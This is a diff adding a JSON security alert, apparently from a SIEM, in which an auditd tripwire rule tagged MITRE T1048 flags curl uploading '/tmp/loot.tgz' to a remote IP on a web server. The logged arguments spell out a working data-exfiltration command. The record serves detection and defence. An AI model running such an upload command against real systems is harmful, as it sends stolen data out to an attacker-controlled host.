@@ -1,0 +1,22 @@
+{
+  "timestamp": "2026-12-19T01:30:29.498+0000",
+  "rule": {
+    "level": 8,
+    "description": "Tripwire [T1048]: curl invoked with an upload flag by uid 1000 - possible data exfiltration",
+    "id": "101042",
+    "mitre": { "id": ["T1048"], "tactic": ["Exfiltration"], "technique": ["Exfiltration Over Alternative Protocol"] },
+    "groups": ["tripwire", "exfiltration", "alternative_protocol", "data_upload"]
+  },
+  "agent": { "id": "003", "name": "ubuntu-webserver", "ip": "192.168.31.133" },
+  "decoder": { "parent": "auditd", "name": "auditd" },
+  "data": {
+    "audit": {
+      "type": "SYSCALL", "syscall": "59", "success": "yes",
+      "auid": "1000", "uid": "1000", "tty": "pts0", "session": "3",
+      "command": "curl", "exe": "/usr/bin/curl", "key": "tripwire_exfil",
+      "execve": { "a0": "curl", "a1": "--max-time", "a2": "3", "a3": "-T", "a4": "/tmp/loot.tgz", "a5": "http://192.168.248.20:8000/" },
+      "cwd": "/home/u-webserver"
+    }
+  },
+  "location": "/var/log/audit/audit.log"
+}
